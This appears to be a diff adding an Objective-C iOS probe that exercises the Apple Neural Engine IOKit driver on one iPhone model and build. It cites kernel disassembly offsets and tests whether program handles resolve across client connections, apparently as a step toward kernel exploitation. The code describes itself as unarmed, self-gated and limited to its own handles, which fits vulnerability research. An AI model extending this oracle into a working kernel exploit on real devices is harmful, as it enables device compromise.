@@ -1,0 +1,334 @@
+// P218AneCrossHandle.m — p218: 17 Pro Max (iPhone18,2 / 24C65 ONLY) unarmed ANE cross-client
+// programHandle global lookup oracle (note 322 A1, static-verified on 24C65 AppleH16ANEInterface).
+//
+// Side-effect-free oracle design (all verified by disassembly on 24C65):
+//   DirectPath sel 6 MemoryUnMapRequest: sin=0xc28 (3112), sout=0, scalarIn=0, scalarOut=0.
+//   Wrapper 0x8d17fa0 writes [clientDevice] into kernel copy at sin+0xc00 (so handle_a slot at
+//   S+0x1888 is kernel-supplied, not user-spoofable). createMapRequestFromParams (0x8c6abe4)
+//   copies sin+0xc08 -> S+0x1890 (handle_b, looked up by GLOBAL device-wide lookup 0x8c62b90
+//   with NO owner-client match) and sin+0xc14 -> S+0x189c (index u32).
+//   MemoryUnMapRequest_locked (0x8c6d53c) checks handle_a via client-scoped 0x8c5a57c, then
+//   global lookup on handle_b:
+//     - if handle_a scope check OR global handle_b lookup fails -> returns 0xe00002f0
+//       (0x8c6d724: add w20, 0xe00002c2, #0x2e -> cleanup return).
+//     - if global handle_b lookup SUCCEEDS, index S+0x189c is bounds-checked; we set
+//       sin+0xc14 index = 0x1000 which is BOTH >= 0x100 (flagclear path 0x8c6d778 -> 0x8c6d884)
+//       AND >= capacity for any real program table -> returns 0xe00002c2 via 0x8c6d730/0x8c6d754
+//       (pure stack cleanup return BEFORE any table indexing, map, or unmap — zero side effects).
+//   So kr==0xe00002f0 = lookup miss; kr!=0xe00002f0 (expect 0xe00002c2) = global handle_b RESOLVED
+//   on that connection. Running same handle_b on connA and connB tests cross-client resolution
+//   with ONLY our own process's handles — never touches other processes' programs or memory.
+//
+// Kill switch p218_noarm.txt and s_p218_once before O_TRUNC log. Strict SKU gate iPhone18,2 + 24C65.
+// Always unarmed. hasKread=NO (never sets hasKread).
+
+#import "P218AneCrossHandle.h"
+#include <dlfcn.h>
+#include <fcntl.h>
+#include <mach/mach.h>
+#include <objc/message.h>
+#include <stdio.h>
+#include <string.h>
+#include <sys/sysctl.h>
+#include <unistd.h>
+
+static int p218_fd = -1;
+
+static void p218_log(NSString *fmt, ...) {
+    if (p218_fd < 0) return;
+    va_list ap; va_start(ap, fmt);
+    NSString *s = [[NSString alloc] initWithFormat:fmt arguments:ap];
+    va_end(ap);
+    NSData *d = [[s stringByAppendingString:@"\n"] dataUsingEncoding:NSUTF8StringEncoding];
+    if (d.length) {
+        ssize_t w = write(p218_fd, d.bytes, d.length);
+        (void)w;
+        fcntl(p218_fd, F_FULLFSYNC);
+    }
+}
+
+typedef CFMutableDictionaryRef (*fn_match)(const char *);
+typedef uint32_t (*fn_get_svc)(mach_port_t, CFMutableDictionaryRef);
+typedef int (*fn_open)(uint32_t, mach_port_t, uint32_t, uint32_t *);
+typedef int (*fn_close)(uint32_t);
+typedef int (*fn_rel)(uint32_t);
+typedef int (*fn_call_struct)(uint32_t, uint32_t, const void *, size_t, void *, size_t *);
+
+static fn_open p_open;
+static fn_close p_close;
+static fn_rel p_rel;
+static fn_call_struct p_call_s;
+
+static int p218_iosvc_close(uint32_t *c) {
+    if (!c || !*c) return 0;
+    int kr = p_close(*c);
+    *c = 0;
+    return kr;
+}
+
+static uint64_t p218_handle_of(id model) {
+    SEL s = NSSelectorFromString(@"programHandle");
+    if (model && [model respondsToSelector:s]) return ((uint64_t (*)(id, SEL))objc_msgSend)(model, s);
+    return 0;
+}
+
+static uint32_t p218_oracle_unmap_oob(uint32_t conn, uint64_t hb) {
+    uint8_t sinb[0xc28];
+    memset(sinb, 0, sizeof(sinb));
+    memcpy(sinb + 0xc08, &hb, 8);     // handle_b (global lookup 0x8c62b90)
+    uint32_t idx = 0x1000;           // guaranteed OOB index -> pure error return before any unmap
+    memcpy(sinb + 0xc14, &idx, 4);
+    size_t osz = 0;
+    int kr = p_call_s(conn, 6, sinb, sizeof(sinb), NULL, &osz);
+    return (uint32_t)kr;
+}
+
+static NSString *p218_session_hint(uint32_t conn, uint64_t h, uint8_t hintType) {
+    uint8_t sinb[56]; uint8_t sout[24];
+    memset(sinb, 0, sizeof(sinb));
+    memset(sout, 0xAA, sizeof(sout));
+    memcpy(sinb, &h, 8);
+    sinb[8] = hintType;
+    size_t osz = sizeof(sout);
+    int kr = p_call_s(conn, 7, sinb, sizeof(sinb), sout, &osz);
+    NSString *hexs = @"";
+    if (osz <= sizeof(sout)) {
+        NSMutableString *ms = [NSMutableString string];
+        for (size_t i = 0; i < osz; i++) [ms appendFormat:@"%02x", sout[i]];
+        hexs = ms;
+    }
+    return [NSString stringWithFormat:@"kr=0x%08x osz=%lu sout=%@", (unsigned)kr, (unsigned long)osz, hexs];
+}
+
+@implementation P218AneCrossHandle
+
++ (NSString *)tap {
+    NSString *docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES) firstObject];
+    NSString *noarmP = [docs stringByAppendingPathComponent:@"p218_noarm.txt"];
+    if ([NSFileManager.defaultManager fileExistsAtPath:noarmP]) {
+        return @"p218 KILLED by p218_noarm.txt before log open. hasKread=NO";
+    }
+    static int s_p218_once = 0;
+    if (s_p218_once) return @"p218 already ran in this process — force-quit before re-run (log NOT wiped). hasKread=NO";
+    s_p218_once = 1;
+
+    char osv[32] = "?", machn[64] = "?";
+    size_t lo = sizeof(osv), lm = sizeof(machn);
+    sysctlbyname("kern.osversion", osv, &lo, NULL, 0);
+    sysctlbyname("hw.machine", machn, &lm, NULL, 0);
+
+    p218_fd = open([[docs stringByAppendingPathComponent:@"p218_ane_xclient_log.txt"] UTF8String],
+                   O_CREAT | O_TRUNC | O_WRONLY, 0644);
+    p218_log(@"=== P218 ANE cross-client handle lookup oracle (unarmed, side-effect-free index-OOB probe) ===");
+    p218_log(@"IDENT device=%s os=%s hasKread=NO", machn, osv);
+
+    if (strcmp(machn, "iPhone18,2") != 0 || strcmp(osv, "24C65") != 0) {
+        p218_log(@"SKU gate: only iPhone18,2/24C65 runs this probe (got %s/%s) — skipped. hasKread=NO", machn, osv);
+        close(p218_fd); p218_fd = -1;
+        return [NSString stringWithFormat:@"p218 skipped: SKU %s/%s != iPhone18,2/24C65. hasKread=NO", machn, osv];
+    }
+
+    void *hI = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_NOW | RTLD_LOCAL);
+    fn_match p_match = (fn_match)dlsym(hI, "IOServiceMatching");
+    fn_get_svc p_get = (fn_get_svc)dlsym(hI, "IOServiceGetMatchingService");
+    p_open = (fn_open)dlsym(hI, "IOServiceOpen");
+    p_close = (fn_close)dlsym(hI, "IOServiceClose");
+    p_rel = (fn_rel)dlsym(hI, "IOObjectRelease");
+    p_call_s = (fn_call_struct)dlsym(hI, "IOConnectCallStructMethod");
+    if (!p_match || !p_get || !p_open || !p_close || !p_call_s) {
+        p218_log(@"IOKit dlsym missing — abort. hasKread=NO");
+        close(p218_fd); p218_fd = -1;
+        return @"p218 IOKit symbols missing. hasKread=NO";
+    }
+    uint32_t mainPort = mach_task_self(); // on iOS mach_port_t for host/self IOServiceGetMatchingService uses 0 (kIOMainPortDefault) — try 0 first below
+    (void)mainPort;
+    uint32_t svc = p_get(0, p_match("H1xANELoadBalancer"));
+    if (!svc) svc = p_get(mach_task_self(), p_match("H1xANELoadBalancer"));
+    p218_log(@"H1xANELoadBalancer svc=0x%x", (unsigned)svc);
+
+    uint32_t cA = 0, cB = 0, cT4 = 0;
+    uint32_t krA = p_open(svc, mach_task_self(), 1, &cA);
+    uint32_t krB = p_open(svc, mach_task_self(), 1, &cB);
+    uint32_t krT4 = p_open(svc, mach_task_self(), 4, &cT4);
+    p218_log(@"IOServiceOpen type1 A: kr=0x%08x c=0x%x | type1 B: kr=0x%08x c=0x%x | type4: kr=0x%08x c=0x%x",
+             (unsigned)krA, (unsigned)cA, (unsigned)krB, (unsigned)cB, (unsigned)krT4, (unsigned)cT4);
+
+    // DeviceOpen sel0 on each open connection (sin=136, sout=136)
+    uint32_t conns[3] = { cA, cB, cT4 };
+    const char *cnames[3] = { "connA(t1)", "connB(t1)", "connC(t4)" };
+    NSMutableArray<NSString *> *devOpenQwords = [NSMutableArray array];
+    for (int i = 0; i < 3; i++) {
+        uint32_t c = conns[i];
+        if (!c) continue;
+        uint8_t din[136]; uint8_t dout[136];
+        memset(din, 0, sizeof(din)); memset(dout, 0, sizeof(dout));
+        size_t osz = sizeof(dout);
+        int kr0 = p_call_s(c, 0, din, sizeof(din), dout, &osz);
+        NSMutableString *hx = [NSMutableString string];
+        for (int j = 0; j < 32; j++) [hx appendFormat:@"%02x", dout[j]];
+        p218_log(@"%s DeviceOpen sel0 kr=0x%08x osz=%lu first32=%@", cnames[i], (unsigned)kr0, (unsigned long)osz, hx);
+        // collect nonzero non-pointer qwords from sout as candidate handles
+        for (int q = 0; q < 17; q++) {
+            uint64_t v = 0; memcpy(&v, dout + q*8, 8);
+            if (v != 0 && v < 0xffff000000000000ULL) {
+                [devOpenQwords addObject:[NSString stringWithFormat:@"%llu", (unsigned long long)v]];
+            }
+        }
+    }
+
+    // Mint own ANE program handles via proven _ANEClient loadModel on bundle simple_1in1out.mlmodelc
+    dlopen("/System/Library/PrivateFrameworks/AppleNeuralEngine.framework/AppleNeuralEngine", RTLD_NOW | RTLD_LOCAL);
+    NSMutableArray *clientModels = [NSMutableArray array];
+    NSMutableArray<NSNumber *> *allHandles = [NSMutableArray array];
+    NSMutableArray<NSString *> *handleSources = [NSMutableArray array];
+    id client = nil;
+    Class ModelCls = NSClassFromString(@"_ANEModel");
+    Class ClientCls = NSClassFromString(@"_ANEClient");
+    if (ClientCls) client = ((id (*)(id, SEL))objc_msgSend)(ClientCls, NSSelectorFromString(@"sharedConnection"));
+    NSURL *murl = [[NSBundle mainBundle] URLForResource:@"simple_1in1out" withExtension:@"mlmodelc"];
+    p218_log(@"_ANEClient=%@ sharedConnection=%@ bundle model=%@", ClientCls ? (id)ClientCls : (id)@"nil", client ?: @"nil", murl.path ?: @"nil");
+    if (client && ModelCls && murl) {
+        NSString *uk = [NSString stringWithFormat:@"p218-%d", (int)getpid()];
+        SEL mkSel = NSSelectorFromString(@"modelAtURLWithSourceURL:sourceURL:key:cacheURLIdentifier:");
+        if ([ModelCls respondsToSelector:mkSel]) {
+            id mC = ((id (*)(id, SEL, id, id, id, id))objc_msgSend)(ModelCls, mkSel, murl, murl, uk, uk);
+            NSError *ce = nil;
+            BOOL cok = NO;
+            SEL cSel = NSSelectorFromString(@"compileModel:options:qos:error:");
+            if (mC && [client respondsToSelector:cSel]) {
+                @try { cok = ((BOOL (*)(id, SEL, id, id, unsigned int, NSError **))objc_msgSend)(client, cSel, mC, @{}, 2u, &ce); }
+                @catch (NSException *e) { p218_log(@"compile exc %@", e.reason ?: @"?"); }
+            }
+            p218_log(@"client compileModel ok=%d handle=0x%llx err=%@", (int)cok, (unsigned long long)p218_handle_of(mC), ce.localizedDescription ?: @"nil");
+            SEL lSel = NSSelectorFromString(@"loadModel:options:qos:error:");
+            for (int k = 0; k < 8; k++) {
+                NSString *kk = [NSString stringWithFormat:@"%@-%d", uk, k];
+                id m = ((id (*)(id, SEL, id, id, id, id))objc_msgSend)(ModelCls, mkSel, murl, murl, kk, kk);
+                NSError *le = nil; BOOL lok = NO;
+                if (m && [client respondsToSelector:lSel]) {
+                    @try { lok = ((BOOL (*)(id, SEL, id, id, unsigned int, NSError **))objc_msgSend)(client, lSel, m, @{}, 2u, &le); }
+                    @catch (NSException *e) { p218_log(@"load exc %@", e.reason ?: @"?"); }
+                }
+                uint64_t h = p218_handle_of(m);
+                p218_log(@"client loadModel[%d] ok=%d handle=0x%llx errCode=%ld", k, (int)lok, (unsigned long long)h, (long)le.code);
+                if (m && lok) [clientModels addObject:@[m, m]];
+                if (h) { [allHandles addObject:@(h)]; [handleSources addObject:[NSString stringWithFormat:@"client[%d]", k]]; }
+            }
+        }
+    }
+
+    // Door B _ANEInMemoryModel weightless ReLU — mint up to 4 more handles (benign, zero weights)
+    NSMutableArray *inMemModels = [NSMutableArray array];
+    Class DescCls = NSClassFromString(@"_ANEInMemoryModelDescriptor");
+    Class InMemCls = NSClassFromString(@"_ANEInMemoryModel");
+    if (DescCls && InMemCls) {
+        NSDictionary *uSpec = @{@"InputName": @"in0", @"Name": @"in0", @"InputType": @"Float16",
+                                @"InputWidth": @4, @"InputHeight": @1, @"InputChannels": @4, @"InputDepth": @1,
+                                @"BatchSize": @1, @"InputInterleave": @1};
+        NSDictionary *outSpec = @{@"OutputName": @"out0", @"Name": @"out0", @"Bottom": @"u0", @"BottomProducingUnitName": @"u0",
+                                  @"OutputType": @"Float16", @"OutputWidth": @4, @"OutputHeight": @1, @"OutputChannels": @4,
+                                  @"OutputDepth": @1, @"OutputBatchSize": @1, @"OutputInterleave": @1};
+        NSDictionary *u0 = @{@"Name": @"u0", @"Type": @"Neuron", @"Bottom": @[@"in0"], @"Params": @{@"Type": @"ReLU"},
+                             @"OutputType": @"Float16", @"OutputChannels": @4};
+        NSDictionary *nd = @{@"Inputs": @[@"in0"], @"Units": @[@"u0"], @"Outputs": @[@"out0"],
+                             @"out0": outSpec, @"u0": u0, @"in0": uSpec};
+        NSDictionary *root = @{@"Version": @"1.0.5", @"Networks": @[@"net"], @"net": nd,
+                               @"Inputs": @[@"in0"], @"in0": uSpec, @"Outputs": @[@"out0"], @"out0": outSpec,
+                               @"Units": @[@"u0"], @"u0": u0};
+        NSData *ndData = [NSPropertyListSerialization dataWithPropertyList:root format:NSPropertyListBinaryFormat_v1_0 options:0 error:nil];
+        NSData *optD = [NSPropertyListSerialization dataWithPropertyList:@{} format:NSPropertyListXMLFormat_v1_0 options:0 error:nil];
+        for (int k = 0; k < 4; k++) {
+            @try {
+                id desc = ((id (*)(id, SEL, id, id, id))objc_msgSend)(DescCls, NSSelectorFromString(@"modelWithNetworkDescription:weights:optionsPlist:"), ndData, @{}, optD);
+                id inMem = desc ? ((id (*)(id, SEL, id))objc_msgSend)(InMemCls, NSSelectorFromString(@"inMemoryModelWithDescriptor:"), desc) : nil;
+                NSError *ce = nil, *le = nil;
+                BOOL cok = inMem ? ((BOOL (*)(id, SEL, unsigned long, id, NSError **))objc_msgSend)(inMem, NSSelectorFromString(@"compileWithQoS:options:error:"), 1ul, @{}, &ce) : NO;
+                BOOL lok = NO;
+                if (cok) lok = ((BOOL (*)(id, SEL, unsigned long, id, NSError **))objc_msgSend)(inMem, NSSelectorFromString(@"loadWithQoS:options:error:"), 1ul, @{}, &le);
+                uint64_t h = p218_handle_of(inMem);
+                p218_log(@"DoorB ReLU[%d] compile=%d load=%d handle=0x%llx cErr=%@ lErr=%@", k, (int)cok, (int)lok, (unsigned long long)h,
+                         ce.localizedDescription ?: @"nil", le.localizedDescription ?: @"nil");
+                if (inMem && lok) [inMemModels addObject:inMem];
+                if (h) { [allHandles addObject:@(h)]; [handleSources addObject:[NSString stringWithFormat:@"doorB[%d]", k]]; }
+            } @catch (NSException *e) {
+                p218_log(@"DoorB exc: %@", e.reason ?: @"?");
+            }
+        }
+    }
+
+    // Handle entropy/format summary
+    p218_log(@"Minted %lu handles total", (unsigned long)allHandles.count);
+    for (NSUInteger i = 0; i < allHandles.count; i++) {
+        uint64_t a = allHandles[i].unsignedLongLongValue;
+        for (NSUInteger j = i + 1; j < allHandles.count && j < i + 4; j++) {
+            uint64_t b = allHandles[j].unsignedLongLongValue;
+            p218_log(@"  pair %@[%@] diff=%lld xor=0x%llx",
+                     handleSources[i], handleSources[j], (long long)(b - a), (unsigned long long)(a ^ b));
+        }
+    }
+
+    // SessionHint sel 7 (client-scoped control, read-only)
+    if (cA && allHandles.count > 0) {
+        uint64_t h0 = allHandles[0].unsignedLongLongValue;
+        p218_log(@"SessionHint control on connA own h0=0x%llx t2: %@", (unsigned long long)h0, p218_session_hint(cA, h0, 2));
+        p218_log(@"SessionHint on connB with connA h0 t2: %@", p218_session_hint(cB ? cB : cA, h0, 2));
+    }
+
+    // A1 cross-client global lookup oracle via sel6 UnMap with index=0x1000 (pure lookup then OOB index reject)
+    NSMutableSet<NSNumber *> *candSet = [NSMutableSet set];
+    for (NSNumber *n in allHandles) [candSet addObject:n];
+    for (NSString *s in devOpenQwords) {
+        unsigned long long v = strtoull(s.UTF8String, NULL, 10);
+        if (v) [candSet addObject:@(v)];
+    }
+    // Fixed sentinels + own handles in deterministic order
+    NSMutableArray<NSNumber *> *ordered = [NSMutableArray arrayWithArray:@[@0ULL, @1ULL, @0xdeadbeefULL, @0xdeadbeefcafebabeULL]];
+    for (NSNumber *n in candSet) if (![ordered containsObject:n]) [ordered addObject:n];
+
+    p218_log(@"Running UnMap lookup oracle on %lu candidate handle_b values (index=0x1000 OOB -> no unmap possible)...", (unsigned long)ordered.count);
+    int hitA = 0, hitB = 0, hitT4 = 0;
+    for (NSUInteger i = 0; i < ordered.count; i++) {
+        uint64_t hb = ordered[i].unsignedLongLongValue;
+        uint32_t kr1 = cA ? p218_oracle_unmap_oob(cA, hb) : 0xdead;
+        uint32_t kr2 = cB ? p218_oracle_unmap_oob(cB, hb) : 0xdead;
+        uint32_t kr4 = cT4 ? p218_oracle_unmap_oob(cT4, hb) : 0xdead;
+        BOOL m1 = (kr1 != 0xe00002f0u), m2 = (kr2 != 0xe00002f0u), m4 = (kr4 != 0xe00002f0u);
+        if (m1) hitA++;
+        if (m2) hitB++;
+        if (m4) hitT4++;
+        p218_log(@"  hb=0x%016llx -> A(t1) kr=0x%08x%s | B(t1) kr=0x%08x%s | C(t4) kr=0x%08x%s",
+                 (unsigned long long)hb,
+                 (unsigned)kr1, m1 ? " [NON-2f0]" : "",
+                 (unsigned)kr2, m2 ? " [NON-2f0]" : "",
+                 (unsigned)kr4, m4 ? " [NON-2f0]" : "");
+    }
+    p218_log(@"ORACLE SUMMARY: non-0x2f0 (lookup-resolved past global lookup) counts: A(t1)=%d B(t1)=%d C(t4)=%d out of %lu candidates.",
+             hitA, hitB, hitT4, (unsigned long)ordered.count);
+    p218_log(@"Interpretation: kr=0xe00002f0 means lookup miss (handle_a scope or global handle_b miss; handle_a is kernel-filled so 0x2f0 = handle_b global miss once scope works). kr=0xe00002c2 or other non-2f0 on real handle_b proves global handle_b resolved on that connection. Same hb resolving on multiple distinct connections = cross-client global lookup confirmed with self-owned handles only. hasKread=NO");
+
+    // Clean up: unload all ANE models before closing UCs
+    if (client) {
+        for (NSArray *pair in clientModels) {
+            id m = pair[0];
+            SEL uSel = NSSelectorFromString(@"unloadModel:options:qos:error:");
+            if ([client respondsToSelector:uSel]) {
+                @try { NSError *ue = nil; ((BOOL (*)(id, SEL, id, id, unsigned int, NSError **))objc_msgSend)(client, uSel, m, @{}, 2u, &ue); }
+                @catch (__unused NSException *e) {}
+            }
+        }
+    }
+    for (id inMem in inMemModels) {
+        @try { NSError *ue = nil; ((BOOL (*)(id, SEL, unsigned long, NSError **))objc_msgSend)(inMem, NSSelectorFromString(@"unloadWithQoS:error:"), 1ul, &ue); }
+        @catch (__unused NSException *e) {}
+    }
+    p218_log(@"Cleanup done: unloaded %lu client models and %lu DoorB models.", (unsigned long)clientModels.count, (unsigned long)inMemModels.count);
+
+    p218_iosvc_close(&cA); p218_iosvc_close(&cB); p218_iosvc_close(&cT4);
+    if (svc && p_rel) p_rel(svc);
+    p218_log(@"DONE p218. hasKread=NO. Log p218_ane_xclient_log.txt");
+    close(p218_fd); p218_fd = -1;
+    return [NSString stringWithFormat:@"p218 done (non-2f0 lookup hits A=%d B=%d C=%d of %lu). hasKread=NO. Log p218_ane_xclient_log.txt",
+            hitA, hitB, hitT4, (unsigned long)ordered.count];
+}
+
+@end
